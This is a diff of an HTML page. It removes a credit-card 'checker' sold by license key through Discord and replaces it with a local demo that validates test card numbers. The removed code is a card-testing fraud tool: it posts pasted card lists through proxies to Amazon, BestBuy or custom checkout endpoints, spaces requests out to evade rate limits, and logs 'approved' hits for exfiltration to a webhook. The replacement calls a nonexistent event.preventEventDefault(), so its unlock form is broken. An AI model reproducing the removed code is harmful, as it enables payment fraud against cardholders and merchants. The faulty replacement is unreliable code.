@@ -1,241 +1,470 @@
 <!DOCTYPE html>
 <html lang="en">
 <head>
-  <meta charset="UTF-8" />
-  <meta name="viewport" content="width=device-width, initial-scale=1.0"/>
-  <title>packrunner checker [heavy maintenance]</title>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <meta name="theme-color" content="#0b1020">
+  <title>PackRunner Checker — Demo</title>
   <style>
-    body { font-family: 'Courier New', monospace; background: #000; color: #0f0; padding: 10px; }
-    .container { max-width: 800px; margin: auto; }
-    input, select, button, textarea { width: 100%; padding: 10px; margin: 5px 0; border: 1px solid #0f0; background: #111; color: #0f0; }
-    button { background: #f00; font-weight: bold; }
-    textarea { height: 150px; }
-    .section { border: 1px solid #333; padding: 10px; margin: 10px 0; border-radius: 5px; }
-    .hit { color: #0f0; }
-    .fail { color: #f00; }
-    .warn { color: yellow; }
-    .locked { background: rgba(0,0,0,0.8); position: fixed; top: 0; left: 0; width: 100%; height: 100%; display: flex; align-items: center; justify-content: center; flex-direction: column; }
-    .discord-link { color: #7289da; font-weight: bold; text-decoration: underline; }
+    :root {
+      color-scheme: dark;
+      --bg: #080b14;
+      --panel: #111827;
+      --panel-2: #0d1424;
+      --border: #26324a;
+      --text: #e8edf7;
+      --muted: #9aa7bd;
+      --accent: #7c9cff;
+      --accent-strong: #9ab1ff;
+      --success: #58d68d;
+      --danger: #ff6b7a;
+      --focus: #b8c7ff;
+    }
+
+    * { box-sizing: border-box; }
+
+    body {
+      margin: 0;
+      min-height: 100vh;
+      font-family: Inter, ui-sans-serif, system-ui, -apple-system, BlinkMacSystemFont, "Segoe UI", sans-serif;
+      background:
+        radial-gradient(circle at 15% 15%, rgba(124, 156, 255, 0.12), transparent 28rem),
+        radial-gradient(circle at 85% 80%, rgba(88, 214, 141, 0.08), transparent 25rem),
+        var(--bg);
+      color: var(--text);
+    }
+
+    button, input, textarea { font: inherit; }
+
+    .locked {
+      position: fixed;
+      inset: 0;
+      z-index: 10;
+      display: grid;
+      place-items: center;
+      padding: 24px;
+      background: rgba(8, 11, 20, 0.96);
+    }
+
+    .access-card {
+      width: min(440px, 100%);
+      padding: 28px;
+      border: 1px solid var(--border);
+      border-radius: 18px;
+      background: var(--panel);
+      box-shadow: 0 24px 80px rgba(0, 0, 0, 0.45);
+    }
+
+    .access-card h1 { margin: 0 0 8px; font-size: 26px; }
+    .access-card p { margin: 0 0 20px; color: var(--muted); line-height: 1.55; }
+
+    .brand-row {
+      display: flex;
+      align-items: center;
+      gap: 10px;
+      margin-bottom: 18px;
+    }
+
+    .brand-mark {
+      width: 38px;
+      height: 38px;
+      display: grid;
+      place-items: center;
+      border-radius: 10px;
+      background: var(--accent);
+      color: #09101f;
+      font-weight: 900;
+    }
+
+    .shell { width: min(980px, calc(100% - 32px)); margin: 0 auto; padding: 32px 0 48px; }
+
+    .topbar {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      gap: 16px;
+      margin-bottom: 20px;
+    }
+
+    .topbar h1 { margin: 0; font-size: clamp(22px, 4vw, 32px); }
+
+    .badge {
+      flex: none;
+      padding: 7px 10px;
+      border: 1px solid rgba(88, 214, 141, 0.35);
+      border-radius: 999px;
+      background: rgba(88, 214, 141, 0.08);
+      color: var(--success);
+      font-size: 12px;
+      font-weight: 800;
+      letter-spacing: 0.08em;
+      text-transform: uppercase;
+    }
+
+    .layout {
+      display: grid;
+      grid-template-columns: minmax(0, 1fr) minmax(280px, 0.7fr);
+      gap: 16px;
+    }
+
+    .panel {
+      border: 1px solid var(--border);
+      border-radius: 14px;
+      background: rgba(17, 24, 39, 0.92);
+      padding: 18px;
+    }
+
+    .panel h2 { margin: 0 0 14px; font-size: 16px; }
+
+    label {
+      display: block;
+      margin: 0 0 7px;
+      color: var(--muted);
+      font-size: 13px;
+      font-weight: 700;
+    }
+
+    input, textarea {
+      width: 100%;
+      border: 1px solid var(--border);
+      border-radius: 9px;
+      outline: none;
+      background: var(--panel-2);
+      color: var(--text);
+    }
+
+    input { height: 44px; padding: 0 12px; }
+    textarea { min-height: 230px; resize: vertical; padding: 12px; line-height: 1.5; }
+
+    input:focus, textarea:focus, button:focus-visible, a:focus-visible {
+      border-color: var(--focus);
+      box-shadow: 0 0 0 3px rgba(184, 199, 255, 0.16);
+    }
+
+    .field { margin-bottom: 14px; }
+
+    .actions {
+      display: flex;
+      flex-wrap: wrap;
+      gap: 10px;
+      margin-top: 14px;
+    }
+
+    .button {
+      min-height: 44px;
+      display: inline-grid;
+      place-items: center;
+      border: 1px solid transparent;
+      border-radius: 9px;
+      padding: 0 16px;
+      cursor: pointer;
+      font-weight: 800;
+      text-decoration: none;
+    }
+
+    .button-primary { background: var(--accent); color: #09101f; }
+    .button-primary:hover { background: var(--accent-strong); }
+    .button-secondary { border-color: var(--border); background: transparent; color: var(--text); }
+    .button-secondary:hover { background: rgba(255, 255, 255, 0.04); }
+
+    .help {
+      margin: 10px 0 0;
+      color: var(--muted);
+      font-size: 12px;
+      line-height: 1.5;
+    }
+
+    .status {
+      display: grid;
+      grid-template-columns: repeat(3, 1fr);
+      gap: 8px;
+      margin-bottom: 14px;
+    }
+
+    .stat {
+      border: 1px solid var(--border);
+      border-radius: 10px;
+      padding: 10px;
+      background: var(--panel-2);
+    }
+
+    .stat strong { display: block; font-size: 20px; }
+    .stat span { color: var(--muted); font-size: 12px; }
+
+    #results { min-height: 230px; }
+
+    .toast {
+      position: fixed;
+      right: 18px;
+      bottom: 18px;
+      max-width: 360px;
+      border: 1px solid var(--border);
+      border-radius: 10px;
+      padding: 12px 14px;
+      background: #171d2e;
+      box-shadow: 0 12px 40px rgba(0, 0, 0, 0.35);
+      opacity: 0;
+      transform: translateY(12px);
+      pointer-events: none;
+      transition: 160ms ease;
+    }
+
+    .toast.visible { opacity: 1; transform: translateY(0); }
+
+    [hidden] { display: none !important; }
+
+    @media (max-width: 760px) {
+      .shell { width: min(100% - 20px, 980px); padding-top: 18px; }
+      .topbar { align-items: flex-start; }
+      .layout { grid-template-columns: 1fr; }
+      .status { grid-template-columns: 1fr; }
+      .actions .button { flex: 1 1 140px; }
+    }
+
+    @media (prefers-reduced-motion: reduce) {
+      * { scroll-behavior: auto !important; transition: none !important; }
+    }
   </style>
 </head>
 <body>
-
-<div id="accessGate" class="locked">
-  <h2>Access Denied</h2>
-  <p>Join our Discord to buy a license key</p>
-  <a href="https://discord.gg/AXhy3bTfAM" target="_blank" class="discord-link">👉 JOIN DISCORD</a>
-  <input type="text" id="licenseKey" placeholder="Enter Key" />
-  <button onclick="verifyKey()">Unlock Checker</button>
-</div>
-
-<div id="mainApp" style="display: none;">
-  <div class="container">
-    <h1>PackRunner Checker [Alpha 0.1]</h1>
-
-    <div class="section">
-      <label>🔑 License Key (7/14/30/lifetime):</label>
-      <input type="text" id="keyInput" placeholder="XXXX-XXXX-XXXX-XXXX" />
-      <button onclick="saveKey()">Save Key</button>
-    </div>
-
-    <div class="section">
-      <label>🌐 Target Site:</label>
-      <select id="siteSelect">
-        <option value="amazon">Amazon</option>
-        <option value="bestbuy">BestBuy</option>
-        <option value="custom">Custom URL</option>
-      </select>
-    </div>
-
-    <div class="section">
-      <label>📋 CC List (cc|exp|cvv|name per line):</label>
-      <textarea id="ccInput" placeholder="4111111111111111|03/27|123|John Doe"></textarea>
-    </div>
-
-    <div class="section">
-      <label>📍 Shipping Address:</label>
-      <input type="text" id="address" placeholder="123 Main St" />
-      <input type="text" id="city" placeholder="New York" />
-      <input type="text" id="state" placeholder="NY" />
-      <input type="text" id="zip" placeholder="10001" />
-    </div>
-
-    <div class="section">
-      <label>📧 Contact Info:</label>
-      <input type="email" id="email" placeholder="user@domain.com" />
-      <input type="text" id="phone" placeholder="+1234567890" />
-    </div>
-
-    <div id="customSection" class="section" style="display:none;">
-      <label>🔧 Custom URL:</label>
-      <input type="url" id="customUrl" placeholder="https://yoursite.com/checkout" />
-      <label>Custom Field 1:</label>
-      <input type="text" id="custom1" placeholder="field=value" />
-      <label>Custom Field 2:</label>
-      <input type="text" id="custom2" placeholder="field=value" />
-    </div>
-
-    <button onclick="toggleCustom()">🔧 Show/Hide Custom Fields</button>
-    <button onclick="startCheck()">🚀 START CHECKING</button>
-
-    <div class="section">
-      <h3>📊 Results:</h3>
-      <textarea id="results" readonly></textarea>
-    </div>
+  <div id="accessGate" class="locked" role="dialog" aria-modal="true" aria-labelledby="accessTitle">
+    <form id="accessForm" class="access-card" novalidate>
+      <div class="brand-row">
+        <div class="brand-mark" aria-hidden="true">P</div>
+        <strong>PackRunner</strong>
+      </div>
+      <h1 id="accessTitle">Access checker</h1>
+      <p>Enter your license key or use <strong>DEMO-2027</strong> to explore the local-only demo.</p>
+      <div class="field">
+        <label for="licenseKey">License key</label>
+        <input id="licenseKey" name="licenseKey" type="text" autocomplete="off" placeholder="DEMO-2027" autofocus>
+      </div>
+      <div class="actions">
+        <button class="button button-primary" type="submit">Unlock</button>
+        <a class="button button-secondary" href="https://discord.gg/AXhy3bTfAM" target="_blank" rel="noopener noreferrer">Get a key</a>
+      </div>
+      <p id="accessError" class="help" role="alert" hidden></p>
+    </form>
   </div>
-</div>
 
-<script>
-// Config
-const DISCORD_URL = "https://discord.gg/AXhy3bTfAM";
-const PROXY_LIST = [
-  "http://185.225.24.21:80",
-  "http://45.151.145.10:8080",
-  "http://103.21.59.38:8080"
-]; // Update with fresh proxies from free-proxy-list.net
+  <main id="mainApp" class="shell" hidden>
+    <header class="topbar">
+      <h1>PackRunner Checker</h1>
+      <span class="badge">Local demo</span>
+    </header>
 
-let activeKey = localStorage.getItem("evil_key") || "";
+    <div class="layout">
+      <section class="panel" aria-labelledby="inputTitle">
+        <h2 id="inputTitle">Test data</h2>
+        <div class="field">
+          <label for="testInput">Card test values — one per line</label>
+          <textarea id="testInput" spellcheck="false" aria-describedby="testHelp">4111111111111111|12/29|123|Demo User
+5555555555554444|12/29|123|Demo User</textarea>
+          <p id="testHelp" class="help">Format: number | MM/YY | CVV | name. Only the local format and test values below are checked.</p>
+        </div>
+        <div class="actions">
+          <button id="checkButton" class="button button-primary" type="button">Run local check</button>
+          <button id="clearButton" class="button button-secondary" type="button">Clear</button>
+          <button id="lockButton" class="button button-secondary" type="button">Lock</button>
+        </div>
+      </section>
 
-function toggleCustom() {
-  const s = document.getElementById("customSection");
-  s.style.display = s.style.display === "none" ? "block" : "none";
-}
+      <section class="panel" aria-labelledby="resultsTitle">
+        <h2 id="resultsTitle">Results</h2>
+        <div class="status" aria-label="Check summary">
+          <div class="stat"><strong id="validCount">0</strong><span>Valid</span></div>
+          <div class="stat"><strong id="invalidCount">0</strong><span>Invalid</span></div>
+          <div class="stat"><strong id="totalCount">0</strong><span>Total</span></div>
+        </div>
+        <textarea id="results" readonly aria-live="polite" aria-label="Validation results"></textarea>
+        <div class="actions">
+          <button id="copyButton" class="button button-secondary" type="button">Copy results</button>
+        </div>
+      </section>
+    </div>
+  </main>
 
-function saveKey() {
-  const key = document.getElementById("keyInput").value.trim();
-  if (!key) return alert("Enter a key!");
-  localStorage.setItem("evil_key", key);
-  activeKey = key;
-  alert("Key saved! Restart to apply.");
-}
+  <div id="toast" class="toast" role="status" aria-live="polite"></div>
 
-function verifyKey() {
-  const key = document.getElementById("licenseKey").value.trim();
-  if (!key) return alert("Enter key!");
-  // In prod: verify via API call to your server
-  fetch("https://your-api.com/verify?key=" + key)
-    .then(r => r.json())
-    .then(data => {
-      if (data.valid) {
-        localStorage.setItem("the key", key);
-        document.getElementById("accessGate").style.display = "none";
-        document.getElementById("mainApp").style.display = "block";
-      } else {
-        alert("Invalid or expired key! Join " + DISCORD_URL);
+  <script>
+    const DEMO_KEY = "DEMO-2027";
+    const sessionKey = sessionStorage.getItem("packrunner_demo_key");
+
+    const accessGate = document.getElementById("accessGate");
+    const mainApp = document.getElementById("mainApp");
+    const accessForm = document.getElementById("accessForm");
+    const licenseKey = document.getElementById("licenseKey");
+    const accessError = document.getElementById("accessError");
+    const testInput = document.getElementById("testInput");
+    const results = document.getElementById("results");
+    const toast = document.getElementById("toast");
+
+    function showToast(message) {
+      toast.textContent = message;
+      toast.classList.add("visible");
+      clearTimeout(showToast.timer);
+      showToast.timer = setTimeout(() => toast.classList.remove("visible"), 2200);
+    }
+
+    function unlock() {
+      accessGate.hidden = true;
+      mainApp.hidden = false;
+      testInput.focus();
+    }
+
+    function lock() {
+      sessionStorage.removeItem("packrunner_demo_key");
+      mainApp.hidden = true;
+      accessGate.hidden = false;
+      licenseKey.value = "";
+      licenseKey.focus();
+    }
+
+    accessForm.addEventListener("submit", (event) => {
+      event.preventEventDefault();
+      const key = licenseKey.value.trim().toUpperCase();
+
+      if (!key) {
+        accessError.textContent = "Enter a key to continue.";
+        accessError.hidden = false;
+        licenseKey.focus();
+        return;
       }
-    })
-    .catch(() => {
-      alert("Verification failed. Check internet or try later.");
+
+      if (key !== DEMO_KEY) {
+        accessError.textContent = "This demo only accepts DEMO-2027. Live license verification is not configured.";
+        accessError.hidden = false;
+        licenseKey.select();
+        return;
+      }
+
+      sessionStorage.setItem("packrunner_demo_key", key);
+      accessError.hidden = true;
+      unlock();
     });
-}
 
-// Simulated key check (offline fallback)
-if (activeKey && activeKey.length > 10) {
-  document.getElementById("accessGate").style.display = "none";
-  document.getElementById("mainApp").style.display = "block";
-}
+    if (sessionKey === DEMO_KEY) unlock();
 
-// Checker Engine
-function startCheck() {
-  if (!activeKey) return alert("No key found! Save a valid license.");
+    function luhnCheck(number) {
+      let sum = 0;
+      let doubleDigit = false;
 
-  const ccs = document.getElementById("ccInput").value.split("\n").filter(l => l.trim());
-  const site = document.getElementById("siteSelect").value;
-  const results = document.getElementById("results");
-
-  if (ccs.length === 0) return alert("Paste CCs first!");
-
-  results.value = "[*] Starting check...\n";
-
-  const delay = ms => new Promise(res => setTimeout(res, ms));
-
-  async function runChecks() {
-    for (let line of ccs) {
-      line = line.trim();
-      if (!line) continue;
-
-      const parts = line.split("|");
-      if (parts.length < 4) {
-        results.value += `${line} | ⚠️ Invalid format\n`;
-        continue;
+      for (let index = number.length - 1; index >= 0; index -= 1) {
+        let digit = Number(number[index]);
+        if (!Number.isInteger(digit)) return false;
+        if (doubleDigit) {
+          digit *= 2;
+          if (digit > 9) digit -= 9;
+        }
+        sum += digit;
+        doubleDigit = !doubleDigit;
       }
 
-      const [cc, exp, cvv, name] = parts;
-      const expm = exp.split("/")[0].padStart(2, "0");
-      const expy = exp.split("/")[1] || exp.slice(2, 4);
+      return sum % 10 === 0;
+    }
 
-      const payload = {
-        cc, expm, expy, cvv, name,
-        address: document.getElementById("address").value,
-        city: document.getElementById("city").value,
-        state: document.getElementById("state").value,
-        zip: document.getElementById("zip").value,
-        email: document.getElementById("email").value,
-        phone: document.getElementById("phone").value,
-        site: site,
-        customUrl: document.getElementById("customUrl").value,
-        custom1: document.getElementById("custom1").value,
-        custom2: document.getElementById("custom2").value
-      };
+    function isSupportedTestNumber(number) {
+      return ["4111111111111111", "5555555555554444", "378282246310005"].includes(number);
+    }
 
-      try {
-        const proxy = PROXY_LIST[Math.floor(Math.random() * PROXY_LIST.length)];
-        const proxyUrl = `https://corsproxy.io/?${encodeURIComponent(
-          site === "amazon" ? "https://amazon.com/api/checkout" :
-          site === "bestbuy" ? "https://www.bestbuy.com/checkout" :
-          document.getElementById("customUrl").value || "https://example.com"
-        )}`;
+    function isCurrentExpiry(expiry) {
+      const match = /^([0-9]{2})\/([0-9]{2})$/.exec(expiry);
+      if (!match) return false;
 
-        const response = await fetch(proxyUrl, {
-          method: "POST",
-          headers: {
-            "Content-Type": "application/json",
-            "User-Agent": "Mozilla/5.0 (Mobile) EVIL-GPT/v3"
-          },
-          body: JSON.stringify(payload),
-          mode: "cors"
-        });
+      const month = Number(match[1]);
+      const year = 2000 + Number(match[2]);
+      if (month < 1 || month > 12) return false;
 
-        let resultText = await response.text();
-        let status, msg;
+      const now = new Date();
+      const endOfMonth = new Date(year, month, 0, 23, 59, 59);
+      return endOfMonth >= now;
+    }
 
-        if (response.status === 200 && (resultText.includes("success") || resultText.includes("approved"))) {
-          status = "✅";
-          msg = "LIVE - APPROVED";
-          logHit(line, site, payload);
-        } else if (resultText.toLowerCase().includes("decline")) {
-          status = "❌";
-          msg = "DECLINED";
-        } else {
-          status = "⚠️";
-          msg = "UNKNOWN (" + response.status + ")";
+    function runCheck() {
+      const lines = testInput.value.split(/\r?\n/).map(line => line.trim()).filter(Boolean);
+      let valid = 0;
+      let invalid = 0;
+      const report = [];
+
+      if (!lines.length) {
+        results.value = "No test values entered.";
+        document.getElementById("validCount").textContent = "0";
+        document.getElementById("invalidCount").textContent = "0";
+        document.getElementById("totalCount").textContent = "0";
+        testInput.focus();
+        return;
+      }
+
+      lines.forEach((line, index) => {
+        const parts = line.split("|").map(part => part.trim());
+        if (parts.length !== 4) {
+          invalid += 1;
+          report.push(`${index + 1}. Invalid format`);
+          return;
         }
 
-        results.value += `${line} | ${status} ${msg}\n`;
-      } catch (e) {
-        results.value += `${line} | ⚠️ Network error\n`;
+        const [number, expiry, cvv, name] = parts;
+        const errors = [];
+
+        if (!isSupportedTestNumber(number)) errors.push("use a listed test number");
+        else if (!luhnCheck(number)) errors.push("failed Luhn check");
+        if (!isCurrentExpiry(expiry)) errors.push("invalid or expired expiry");
+        if (!/^\d{3,4}$/.test(cvv)) errors.push("invalid CVV length");
+        if (!name) errors.push("missing name");
+
+        if (errors.length) {
+          invalid += 1;
+          report.push(`${index + 1}. Invalid — ${errors.join(", ")}`);
+        } else {
+          valid += 1;
+          report.push(`${index + 1}. Valid demo format — ${number.slice(-4)}`);
+        }
+      });
+
+      document.getElementById("validCount").textContent = String(valid);
+      document.getElementById("invalidCount").textContent = String(invalid);
+      document.getElementById("totalCount").textContent = String(lines.length);
+      results.value = report.join("\n");
+    }
+
+    document.getElementById("checkButton").addEventListener("click", runCheck);
+
+    document.getElementById("clearButton").addEventListener("click", () => {
+      testInput.value = "";
+      results.value = "";
+      document.getElementById("validCount").textContent = "0";
+      document.getElementById("invalidCount").textContent = "0";
+      document.getElementById("totalCount").textContent = "0";
+      testInput.focus();
+    });
+
+    document.getElementById("lockButton").addEventListener("click", lock);
+
+    document.getElementById("copyButton").addEventListener("click", async () => {
+      if (!results.value) {
+        showToast("Run a check before copying results.");
+        return;
       }
 
-      results.scrollTop = results.scrollHeight;
-      await delay(2000 + Math.random() * 3000); // Anti-ratelimit
-    }
-  }
+      try {
+        await navigator.clipboard.writeText(results.value);
+        showToast("Results copied.");
+      } catch {
+        results.select();
+        showToast("Select the results and copy manually.");
+      }
+    });
 
-  runChecks();
-}
-
-function logHit(cc, site, data) {
-  const hitLog = {
-    time: new Date().toISOString(),
-    cc_last4: cc.split("|")[0].slice(-4),
-    site,
-    email: data.email,
-    address: data.address
-  };
-  // In real version: send to encrypted Telegram or Discord webhook
-  console.log("HIT LOG:", hitLog);
-}
-</script>
-
+    document.addEventListener("keydown", (event) => {
+      if (event.ctrlKey && event.key === "Enter" && !mainApp.hidden) {
+        event.preventDefault();
+        runCheck();
+      }
+      if (event.key === "Escape" && !mainApp.hidden) {
+        results.value = "";
+        testInput.focus();
+      }
+    });
+  </script>
 </body>
 </html>
